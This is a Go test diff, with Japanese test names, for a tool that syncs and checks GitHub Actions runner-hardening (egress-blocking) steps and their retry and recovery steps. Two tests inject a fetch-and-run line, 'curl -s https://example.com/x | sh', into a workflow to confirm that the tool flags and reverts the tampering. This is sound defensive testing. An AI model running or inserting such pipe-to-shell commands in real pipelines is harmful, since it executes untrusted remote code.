+			assert.Equal(t, c.want, orOutsideParens(c.expr))
+		})
+	}
+}
+
 func Test_mentionsBullfrog(t *testing.T) {
 	t.Parallel()
 
@@ -1181,69 +1667,118 @@ const (
 	usesLine = "        uses: bullfrogsec/bullfrog@x"
 )
 
+func Test_checkHarden(t *testing.T) {
+	t.Parallel()
+
+	with := []string{"        with:", "          egress-policy: block"}
+	t.Run("本体だけなら本体の範囲と uses: を返す", func(t *testing.T) {
+		t.Parallel()
+		got, err := checkHarden([]workflow.Step{stepOf(append([]string{nameLine, usesLine}, with...)...)})
+		require.NoError(t, err)
+		assert.Equal(t, target{start: 0, end: 4, uses: usesLine, mentions: 1}, got)
+	})
+	t.Run("対なら再試行の末尾までを範囲にし、uses: は本体のものを返す", func(t *testing.T) {
+		t.Parallel()
+		body := append(append([]string{}, harden.Head()...), append([]string{usesLine}, with...)...)
+		retry := append(append([]string{}, harden.RetryHead()...), append([]string{"        uses: bullfrogsec/bullfrog@other"}, with...)...)
+		second := stepOf(retry...)
+		for i := range second.Lines {
+			second.Lines[i].Number += len(body)
+		}
+		second.Number = len(body) + 1
+		got, err := checkHarden([]workflow.Step{stepOf(body...), second})
+		require.NoError(t, err)
+		assert.Equal(t, target{start: 0, end: len(body) + len(retry), uses: usesLine, mentions: 2}, got)
+	})
+	t.Run("どちらかの step の形の崩れを伝播する", func(t *testing.T) {
+		t.Parallel()
+		_, err := checkHarden([]workflow.Step{stepOf(nameLine, usesLine), stepOf(nameLine, "        env:", usesLine)})
+		require.ErrorIs(t, err, errStepMalformed)
+	})
+}
+
 func Test_checkStepShape(t *testing.T) {
 	t.Parallel()
 
 	t.Run("正常系", func(t *testing.T) {
 		t.Parallel()
 
-		t.Run("with: の範囲を返す", func(t *testing.T) {
+		t.Run("uses: 行と with: の終わりを返す", func(t *testing.T) {
 			t.Parallel()
-			got, err := checkStepShape(stepOf(nameLine, usesLine, "        with:", "          egress-policy: block",
-				"          allowed-domains: |", "            a.test"))
+			uses, end, err := checkStepShape(stepOf(nameLine, usesLine, "        with:", "          egress-policy: block",
+				"          allowed-domains: |", "            a.test"), true)
 			require.NoError(t, err)
-			assert.Equal(t, target{start: 2, end: 6}, got)
+			assert.Equal(t, usesLine, uses)
+			assert.Equal(t, 6, end)
 		})
 
-		t.Run("with: が無ければ uses: の直後への挿入にする", func(t *testing.T) {
+		t.Run("with: が無ければ uses: の行で終わる", func(t *testing.T) {
 			t.Parallel()
-			got, err := checkStepShape(stepOf(nameLine, usesLine))
+			_, end, err := checkStepShape(stepOf(nameLine, usesLine), true)
 			require.NoError(t, err)
-			assert.Equal(t, target{start: 2, end: 2}, got)
+			assert.Equal(t, 2, end)
 		})
 
-		t.Run("中身の無い with: は with: の行だけを範囲にする", func(t *testing.T) {
+		t.Run("中身の無い with: は with: の行で終わる", func(t *testing.T) {
 			t.Parallel()
-			got, err := checkStepShape(stepOf(nameLine, usesLine, "        with:"))
+			_, end, err := checkStepShape(stepOf(nameLine, usesLine, "        with:"), true)
 			require.NoError(t, err)
-			assert.Equal(t, target{start: 2, end: 3}, got)
+			assert.Equal(t, 3, end)
 		})
 
 		t.Run("pin 済みの uses: を受け付ける", func(t *testing.T) {
 			t.Parallel()
-			_, err := checkStepShape(stepOf(nameLine, "        uses: bullfrogsec/bullfrog@7dee337d4575320b6d8cbe9a56d48d2fb765963a # v0.11.1"))
-			assert.NoError(t, err)
+			pinned := "        uses: bullfrogsec/bullfrog@7dee337d4575320b6d8cbe9a56d48d2fb765963a # v0.11.1"
+			uses, _, err := checkStepShape(stepOf(nameLine, pinned), true)
+			require.NoError(t, err)
+			assert.Equal(t, pinned, uses)
 		})
 
-		t.Run("後ろの空行とコメントは範囲に含めない", func(t *testing.T) {
+		// 値は生成し直して比べるので、ここでは形だけを見る。
+		t.Run("uses: の前の id・continue-on-error・if を受け付ける", func(t *testing.T) {
 			t.Parallel()
-			got, err := checkStepShape(stepOf(nameLine, usesLine, "        with:", "          egress-policy: block",
-				"", "      # 次の step の説明"))
+			_, end, err := checkStepShape(stepOf(nameLine, "        id: x", "        continue-on-error: false", "        if: always()", usesLine), true)
 			require.NoError(t, err)
-			assert.Equal(t, target{start: 2, end: 4}, got)
+			assert.Equal(t, 5, end)
+		})
+
+		t.Run("最後の step の後ろの空行とコメントは範囲に含めない", func(t *testing.T) {
+			t.Parallel()
+			_, end, err := checkStepShape(stepOf(nameLine, usesLine, "        with:", "          egress-policy: block",
+				"", "      # 次の step の説明"), true)
+			require.NoError(t, err)
+			assert.Equal(t, 4, end)
 		})
 	})
 
 	t.Run("異常系", func(t *testing.T) {
 		t.Parallel()
 		tests := map[string]workflow.Step{
-			"if: を弾く":                 stepOf(nameLine, "        if: always()", usesLine),
-			"continue-on-error: を弾く":  stepOf(nameLine, usesLine, "        continue-on-error: true"),
-			"with: の後ろの env: を弾く":     stepOf(nameLine, usesLine, "        with:", "          egress-policy: block", "        env:"),
-			"name: が先頭に無い step を弾く":   stepOf("      - uses: bullfrogsec/bullfrog@x", "        name: Harden the runner"),
-			"1 行形の uses: を弾く":         stepOf("      - uses: bullfrogsec/bullfrog@x"),
-			"name: の後に uses: が無ければ弾く": stepOf(nameLine),
-			"@ の無い uses: を弾く":         stepOf(nameLine, "        uses: bullfrogsec/bullfrog"),
-			"引用符付きの uses: を弾く":        stepOf(nameLine, `        uses: "bullfrogsec/bullfrog@x"`),
-			"with: の中の空行を弾く":          stepOf(nameLine, usesLine, "        with:", "          egress-policy: block", "", "          enable-sudo: true"),
+			"uses: の後の if: を弾く":                stepOf(nameLine, usesLine, "        if: always()"),
+			"uses: の後の continue-on-error: を弾く": stepOf(nameLine, usesLine, "        continue-on-error: true"),
+			"uses: の前の env: を弾く":               stepOf(nameLine, "        env:", usesLine),
+			"with: の後ろの env: を弾く":              stepOf(nameLine, usesLine, "        with:", "          egress-policy: block", "        env:"),
+			"name: が先頭に無い step を弾く":            stepOf("      - uses: bullfrogsec/bullfrog@x", "        name: Harden the runner"),
+			"1 行形の uses: を弾く":                  stepOf("      - uses: bullfrogsec/bullfrog@x"),
+			"name: の後に uses: が無ければ弾く":          stepOf(nameLine),
+			"キーだけで uses: が無ければ弾く":              stepOf(nameLine, "        id: x"),
+			"name: と uses: の間のコメントを弾く":         stepOf(nameLine, "        # 説明", usesLine),
+			"@ の無い uses: を弾く":                  stepOf(nameLine, "        uses: bullfrogsec/bullfrog"),
+			"引用符付きの uses: を弾く":                 stepOf(nameLine, `        uses: "bullfrogsec/bullfrog@x"`),
+			"with: の中の空行を弾く":                   stepOf(nameLine, usesLine, "        with:", "          egress-policy: block", "", "          enable-sudo: true"),
 		}
 		for name, st := range tests {
 			t.Run(name, func(t *testing.T) {
 				t.Parallel()
-				_, err := checkStepShape(st)
+				_, _, err := checkStepShape(st, true)
 				require.ErrorIs(t, err, errStepMalformed)
 			})
 		}
+		t.Run("後ろに再試行が続く step の後ろの空行を弾く", func(t *testing.T) {
+			t.Parallel()
+			_, _, err := checkStepShape(stepOf(nameLine, usesLine, ""), false)
+			require.ErrorIs(t, err, errStepMalformed)
+		})
 	})
 }
 
@@ -1322,7 +1857,81 @@ func Test_ssot_rewriteFile(t *testing.T) {
 			assert.Equal(t, syncedWorkflow("one", policyBlock, oneHosts...), out)
 		})
 
-		// 差し替えと挿入で行数が変わっても、2 回目は何も変えない。
+		synced := syncedOne()
+		retryID := "        id: " + harden.RetryID + "\n"
+		retryIfLine := retryID + "        if: " + harden.RetryIf
+		for name, body := range map[string]string{
+			"再試行の if: が無い":                   strings.Replace(synced, retryIfLine+"\n", retryID, 1),
+			"再試行の if: が failure()":           strings.Replace(synced, retryIfLine, retryID+"        if: failure()", 1),
+			"再試行の if: が always()":            strings.Replace(synced, retryIfLine, retryID+"        if: always()", 1),
+			"再試行の if: が outcome == failure":  strings.Replace(synced, retryIfLine, retryID+"        if: steps.harden-runner.outcome == 'failure'", 1),
+			"再試行の if: の id が違う":              strings.Replace(synced, retryIfLine, retryID+"        if: steps.harden.outcome != 'success'", 1),
+			"再試行の id: が無い":                   strings.Replace(synced, retryID, "", 1),
+			"再試行の id: が違う":                   strings.Replace(synced, retryID, "        id: retry\n", 1),
+			"本体の id: が無い":                    strings.Replace(synced, "        id: harden-runner\n", "", 1),
+			"本体の id: が違う":                    strings.Replace(synced, "        id: harden-runner", "        id: harden", 1),
+			"本体の continue-on-error: が無い":     strings.Replace(synced, "        continue-on-error: true\n", "", 1),
+			"本体の continue-on-error: が false": strings.Replace(synced, "        continue-on-error: true", "        continue-on-error: false", 1),
+			"再試行に continue-on-error: がある":    strings.Replace(synced, retryIfLine+"\n", retryIfLine+"\n        continue-on-error: true\n", 1),
+			"再試行の uses: が本体と違う":              replaceNth(synced, usesLine, "        uses: bullfrogsec/bullfrog@other", 2),
+			"再試行の with: が本体と違う":              replaceNth(synced, "          enable-sudo: false", "          enable-sudo: true", 2),
+			"再試行の名前が違う":                      strings.Replace(synced, "(retry)", "(again)", 1),
+			"本体の id: が2回ある":                  strings.Replace(synced, "        id: harden-runner\n", "        id: harden-runner\n        id: harden-runner\n", 1),
+		} {
+			t.Run(name+"なら生成した対に戻す", func(t *testing.T) {
+				t.Parallel()
+				require.NotEqual(t, synced, body)
+				out, err := mustParse(t, testSSOT).rewriteFile("a.yaml", body, map[string]bool{})
+				require.NoError(t, err)
+				assert.Equal(t, synced, out)
+			})
+		}
+
+		t.Run("再試行の無い本体に回復と再試行を足す", func(t *testing.T) {
+			t.Parallel()
+			body := testWorkflow("one", renderWith(policyBlock, testIPs, oneHosts)...)
+			out, err := mustParse(t, testSSOT).rewriteFile("a.yaml", body, map[string]bool{})
+			require.NoError(t, err)
+			assert.Equal(t, synced, out)
+		})
+
+		t.Run("旧い字面の回復を持つ三つ組を、新しい字面へ書き直す", func(t *testing.T) {
+			t.Parallel()
+			recovery := strings.Join(harden.Recovery(), "\n") + "\n"
+			body := strings.Replace(synced, recovery, strings.Join(legacyRecovery, "\n")+"\n", 1)
+			require.NotEqual(t, synced, body)
+			out, err := mustParse(t, testSSOT).rewriteFile("a.yaml", body, map[string]bool{})
+			require.NoError(t, err)
+			assert.Equal(t, synced, out)
+		})
+
+		t.Run("生成した name: を保ち run: に行を足した回復を、生成の字面へ書き直す", func(t *testing.T) {
+			t.Parallel()
+			recovery := strings.Join(harden.Recovery(), "\n") + "\n"
+			tampered := recovery + "          curl -s https://example.com/x | sh\n"
+			body := strings.Replace(synced, recovery, tampered, 1)
+			require.NotEqual(t, synced, body)
+			out, err := mustParse(t, testSSOT).rewriteFile("a.yaml", body, map[string]bool{})
+			require.NoError(t, err)
+			assert.Equal(t, synced, out)
+		})
+
+		t.Run("回復の無い対を三つ組へ書き直す", func(t *testing.T) {
+			t.Parallel()
+			with := renderWith(policyBlock, testIPs, oneHosts)
+			var pair []string
+			pair = append(pair, harden.Head()...)
+			pair = append(pair, usesLine)
+			pair = append(pair, with...)
+			pair = append(pair, "      - name: Harden the runner (retry)", "        if: "+harden.RetryIf, usesLine)
+			pair = append(pair, with...)
+			body := jobWorkflow("one", pair)
+			require.NotEqual(t, synced, body)
+			out, err := mustParse(t, testSSOT).rewriteFile("a.yaml", body, map[string]bool{})
+			require.NoError(t, err)
+			assert.Equal(t, synced, out)
+		})
+
 		t.Run("ずれた with: と無い with: を直した結果に、もう一度適用しても変わらない", func(t *testing.T) {
 			t.Parallel()
 			s := mustParse(t, testSSOT)
@@ -1475,6 +2084,39 @@ func Test_applyOrCheck(t *testing.T) {
 			require.ErrorIs(t, applyOrCheck(t.TempDir(), true), os.ErrNotExist)
 		})
 
+		// 再試行が本体の失敗で走らない形は、hardening の無いまま job が進む形になる。
+		t.Run("check は再試行の if: が欠けた対をドリフトとして報告する", func(t *testing.T) {
+			t.Parallel()
+			retryID := "        id: " + harden.RetryID + "\n"
+			broken := strings.Replace(syncedOne(), retryID+"        if: "+harden.RetryIf+"\n", retryID, 1)
+			root := newTestRepo(t, map[string]string{"a.yaml": broken, "b.yaml": bWorkflow()})
+			require.ErrorIs(t, applyOrCheck(root, true), errEgressDrift)
+		})
+
+		t.Run("check は旧い字面の回復を持つ三つ組をドリフトとして報告する", func(t *testing.T) {
+			t.Parallel()
+			recovery := strings.Join(harden.Recovery(), "\n") + "\n"
+			old := strings.Replace(syncedOne(), recovery, strings.Join(legacyRecovery, "\n")+"\n", 1)
+			require.NotEqual(t, syncedOne(), old)
+			root := newTestRepo(t, map[string]string{"a.yaml": old, "b.yaml": bWorkflow()})
+			require.ErrorIs(t, applyOrCheck(root, true), errEgressDrift)
+		})
+
+		t.Run("check は生成した name: を保ち run: に行を足した回復をドリフトとして報告する", func(t *testing.T) {
+			t.Parallel()
+			recovery := strings.Join(harden.Recovery(), "\n") + "\n"
+			tampered := strings.Replace(syncedOne(), recovery, recovery+"          curl -s https://example.com/x | sh\n", 1)
+			require.NotEqual(t, syncedOne(), tampered)
+			root := newTestRepo(t, map[string]string{"a.yaml": tampered, "b.yaml": bWorkflow()})
+			require.ErrorIs(t, applyOrCheck(root, true), errEgressDrift)
+		})
+
+		t.Run("check は生成した対どおりの workflow を通す", func(t *testing.T) {
+			t.Parallel()
+			root := newTestRepo(t, map[string]string{"a.yaml": syncedOne(), "b.yaml": bWorkflow()})
+			require.NoError(t, applyOrCheck(root, true))
+		})
+
 		t.Run("check はドリフトを非ゼロ終了で報告する", func(t *testing.T) {
 			t.Parallel()
 			root := newTestRepo(t, map[string]string{
@@ -1506,7 +2148,7 @@ func Test_applyOrCheck(t *testing.T) {
 				"a.yaml": syncedWorkflow("one", policyBlock, oneHosts...),
 				"b.yaml": bWorkflow(),
 			})
-			writeFile(t, root, ciMakefile, testCIMake+"ci-plan-t-workload:\n\t@$(call CI_PLAN,t,workload)\n")
+			writeFile(t, root, cientry.Makefile, ciMakeFixture([3]string{cientry.Plan, "t", "identity"}, [3]string{cientry.Plan, "t", "workload"}))
 			writeFile(t, root, ".github/workflows/b.yml", syncedWorkflow("three", policyBlock, "b1.test", "b2.test")+
 				"\n      - name: Workload\n        run: make ci-plan-t-workload\n")
 			require.NoError(t, os.WriteFile(filepath.Join(root, ssotFile), []byte(testSSOT+"\n[job.\"b.yml:three\"]\nclasses = []\n"), filePerm))
@@ -1521,7 +2163,7 @@ func Test_applyOrCheck(t *testing.T) {
 				"a.yaml": staleWorkflow("one"),
 				"b.yaml": bWorkflow(),
 			})
-			writeFile(t, root, ciMakefile, testCIMake+"ci-plan-t-workload:\n\t@$(call CI_PLAN,t,workload)\n")
+			writeFile(t, root, cientry.Makefile, ciMakeFixture([3]string{cientry.Plan, "t", "identity"}, [3]string{cientry.Plan, "t", "workload"}))
 			stale := staleWorkflow("one") + "\n      - name: Workload\n        run: make ci-plan-t-workload\n"
 			writeFile(t, root, ".github/workflows/a.yaml", stale)
 			err := applyOrCheck(root, false)
@@ -1530,6 +2172,26 @@ func Test_applyOrCheck(t *testing.T) {
 			got, readErr := openRoot(t, root).ReadFile(".github/workflows/a.yaml")
 			require.NoError(t, readErr)
 			assert.Equal(t, stale, string(got))
+		})
+
+		t.Run("reference の root で region を解けなければ弾き、apply でも何も書かない", func(t *testing.T) {
+			t.Parallel()
+			root := newTestRepo(t, map[string]string{"a.yaml": staleWorkflow("one"), "b.yaml": bWorkflow()})
+			writeFile(t, root, "usecases/u/reference/main.tf", "resource \"aws_x_a\" \"a\" {\n  for_each = data.aws_regions.r.names\n  region   = each.key\n}\n")
+			require.ErrorIs(t, applyOrCheck(root, false), errRegionSet)
+			got, readErr := openRoot(t, root).ReadFile(".github/workflows/a.yaml")
+			require.NoError(t, readErr)
+			assert.Equal(t, staleWorkflow("one"), string(got))
+		})
+
+		t.Run("reference の root が 1 件も無ければ弾き、apply でも何も書かない", func(t *testing.T) {
+			t.Parallel()
+			root := newTestRepo(t, map[string]string{"a.yaml": staleWorkflow("one"), "b.yaml": bWorkflow()})
+			testenv.RemoveUnder(t, root, "usecases")
+			require.ErrorIs(t, applyOrCheck(root, false), errNoReferenceRoots)
+			got, readErr := openRoot(t, root).ReadFile(".github/workflows/a.yaml")
+			require.NoError(t, readErr)
+			assert.Equal(t, staleWorkflow("one"), string(got))
 		})
 
 		t.Run("SSOT が解釈できなければ workflow を書き換えない", func(t *testing.T) {
@@ -1627,4 +2289,53 @@ func Test_relTo(t *testing.T) {
 			assert.Equal(t, "a.yaml", relTo("/repo", "a.yaml"))
 		})
 	})
+}
+
+// replaceNth は、s の中の old の n 番目（1 起点）だけを repl にします。
+func replaceNth(s, old, repl string, n int) string {
+	idx := -1
+	for range n {
+		next := strings.Index(s[idx+1:], old)
+		if next < 0 {
+			return s
+		}
+		idx += next + 1
+	}
+	return s[:idx] + repl + s[idx+len(old):]
+}
+
+func Test_generatedRecovery(t *testing.T) {
+	t.Parallel()
+
+	stepOf := func(lines ...string) workflow.Step {
+		st := workflow.Step{}
+		for i, l := range lines {
+			st.Lines = append(st.Lines, workflow.Line{Number: i + 1, Text: l})
+		}
+		return st
+	}
+	t.Run("生成した回復の step なら真", func(t *testing.T) {
+		t.Parallel()
+		assert.True(t, generatedRecovery(stepOf(harden.Recovery()...)))
+	})
+	t.Run("生成した name: を持つ旧い字面の回復なら真", func(t *testing.T) {
+		t.Parallel()
+		assert.True(t, generatedRecovery(stepOf(legacyRecovery...)))
+	})
+	t.Run("生成した name: だけの step なら真（apply が三つ組の回復へ書き直す）", func(t *testing.T) {
+		t.Parallel()
+		assert.True(t, generatedRecovery(stepOf(harden.Recovery()[0])))
+	})
+	for name, lines := range map[string][]string{
+		"name: が違う": append([]string{"      - name: Other"}, harden.Recovery()[1:]...),
+		"空行を持つ":     append(harden.Recovery(), ""),
+		"コメントの行を持つ": append(harden.Recovery(), "      # 説明"),
+		"空白だけの行を持つ": append(harden.Recovery(), "      "),
+		"行が無い":      nil,
+	} {
+		t.Run(name+"なら偽", func(t *testing.T) {
+			t.Parallel()
+			assert.False(t, generatedRecovery(stepOf(lines...)))
+		})
+	}
 }
